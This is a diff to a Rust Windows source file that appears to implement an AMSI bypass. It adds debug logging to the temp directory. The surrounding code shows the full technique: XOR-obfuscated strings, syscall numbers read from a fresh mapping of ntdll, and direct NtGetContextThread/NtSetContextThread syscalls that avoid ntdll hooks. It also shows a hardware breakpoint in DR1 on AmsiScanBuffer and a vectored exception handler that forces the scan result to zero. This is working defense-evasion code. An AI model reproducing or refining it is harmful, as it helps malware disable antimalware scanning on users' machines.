@@ -32,6 +32,18 @@ use windows::Win32::System::Memory::{
 };
 use windows::Win32::Storage::FileSystem::{CreateFileA, FILE_ATTRIBUTE_NORMAL, FILE_SHARE_READ, OPEN_EXISTING};
 use windows::Win32::Foundation::CloseHandle;
+use windows::Win32::System::Threading::GetCurrentThreadId;
+
+// ── Diagnostic log (remove after debugging) ─────────────────────────────────
+fn dbg_log(msg: &str) {
+    use std::fs::OpenOptions;
+    use std::io::Write;
+    let path = std::env::temp_dir().join("thorn_amsi.log");
+    if let Ok(mut f) = OpenOptions::new().create(true).append(true).open(&path) {
+        let tid = unsafe { GetCurrentThreadId() };
+        let _ = writeln!(f, "[tid={tid}] {msg}");
+    }
+}
 
 // ── Compile-time XOR obfuscation ─────────────────────────────────────────────
 
@@ -86,6 +98,7 @@ unsafe extern "system" fn amsi_veh(info: *mut c_void) -> i32 {
     let rip  = *(ctx.add(OFF_RIP) as *const u64);
 
     if code == 0x8000_0003 && rip == AMSI_ADDR {
+        dbg_log(&format!("VEH HIT code={:#x} rip={:#x} amsi={:#x}", code, rip, AMSI_ADDR));
         *(ctx.add(OFF_RAX) as *mut u64) = 0;
 
         let rsp = *(ctx.add(OFF_RSP) as *const u64);
@@ -123,17 +136,20 @@ unsafe fn get_nt_ssn(func_name_enc: &[u8]) -> Option<u32> {
         FILE_ATTRIBUTE_NORMAL,
         None,
     ).ok()?;
+    dbg_log("ssn: ntdll file opened");
 
     let h_map = CreateFileMappingA(h_file, None, PAGE_READONLY, 0, 0, PCSTR::null()).ok()?;
     let view = MapViewOfFile(h_map, FILE_MAP_READ, 0, 0, 0);
     let _ = CloseHandle(h_map);
     let _ = CloseHandle(h_file);
-    if view.Value.is_null() { return None; }
+    if view.Value.is_null() { dbg_log("ssn: MapViewOfFile null"); return None; }
 
     let base = view.Value as *const u8;
     let name = dec(func_name_enc);
     let rva = export_rva(base, &name);
+    dbg_log(&format!("ssn: export_rva={:#x}", rva));
     let ssn = if rva != 0 { read_ssn(base, rva) } else { None };
+    dbg_log(&format!("ssn: extracted={:?}", ssn));
     let _ = UnmapViewOfFile(view);
     ssn
 }
@@ -252,7 +268,8 @@ unsafe fn setup() -> windows::core::Result<()> {
         GetProcAddress(h_k32, PCSTR(add_veh_name.as_ptr()))
             .ok_or_else(windows::core::Error::from_win32)?,
     );
-    add_veh(1, amsi_veh);
+    let veh = add_veh(1, amsi_veh);
+    dbg_log(&format!("setup: VEH installed handle={:#x}", veh as usize));
     Ok(())
 }
 
@@ -261,12 +278,15 @@ unsafe fn rearm_dr1() -> windows::core::Result<()> {
     // at rearm time the CLR has already loaded amsi.dll).
     let amsi_name = dec(&OBF_AMSI);
     let h_amsi = match GetModuleHandleA(PCSTR(amsi_name.as_ptr())) {
-        Ok(h) => h,
-        Err(_) => return Ok(()), // amsi.dll not loaded yet — nothing to bypass
+        Ok(h) => { dbg_log(&format!("rearm: amsi.dll loaded handle={:#x}", h.0)); h },
+        Err(_) => { dbg_log("rearm: amsi.dll NOT loaded yet — returning early"); return Ok(()); }
     };
     let amsi_fn = dec(&OBF_AMSI_FN);
-    let amsi_addr = GetProcAddress(h_amsi, PCSTR(amsi_fn.as_ptr()))
-        .ok_or_else(windows::core::Error::from_win32)? as u64;
+    let amsi_addr = match GetProcAddress(h_amsi, PCSTR(amsi_fn.as_ptr())) {
+        Some(p) => p as u64,
+        None => { dbg_log("rearm: AmsiScanBuffer NOT found"); return Ok(()); }
+    };
+    dbg_log(&format!("rearm: AmsiScanBuffer={:#x}", amsi_addr));
     AMSI_ADDR = amsi_addr;
 
     #[repr(C, align(16))]
@@ -276,18 +296,23 @@ unsafe fn rearm_dr1() -> windows::core::Result<()> {
     *(p.add(OFF_FLAGS) as *mut u32) = CONTEXT_DEBUG_REGISTERS;
 
     // Read current debug registers via direct syscall (bypasses ntdll hook).
-    if nt_get_context_thread_syscall(CURRENT_THREAD, p) < 0 {
+    let get_ret = nt_get_context_thread_syscall(CURRENT_THREAD, p);
+    dbg_log(&format!("rearm: NtGetContextThread syscall ret={}", get_ret));
+    if get_ret < 0 {
         return Ok(());
     }
 
-    // Already armed? Skip.
-    if *(p.add(OFF_DR1) as *const u64) == amsi_addr { return Ok(()); }
+    let cur_dr1 = *(p.add(OFF_DR1) as *const u64);
+    dbg_log(&format!("rearm: current DR1={:#x}", cur_dr1));
+    if cur_dr1 == amsi_addr { dbg_log("rearm: DR1 already set — skipping"); return Ok(()); }
 
     *(p.add(OFF_DR1) as *mut u64) = amsi_addr;
     let dr7 = *(p.add(OFF_DR7) as *const u64);
     *(p.add(OFF_DR7) as *mut u64) = (dr7 & !0x00F0_000C) | 0x0000_0004;
 
     // Write via direct syscall (bypasses ntdll hook).
-    nt_set_context_thread_syscall(CURRENT_THREAD, p);
+    let set_ret = nt_set_context_thread_syscall(CURRENT_THREAD, p);
+    dbg_log(&format!("rearm: NtSetContextThread syscall ret={} DR1={:#x} DR7={:#x}",
+        set_ret, amsi_addr, (dr7 & !0x00F0_000C) | 0x0000_0004));
     Ok(())
 }
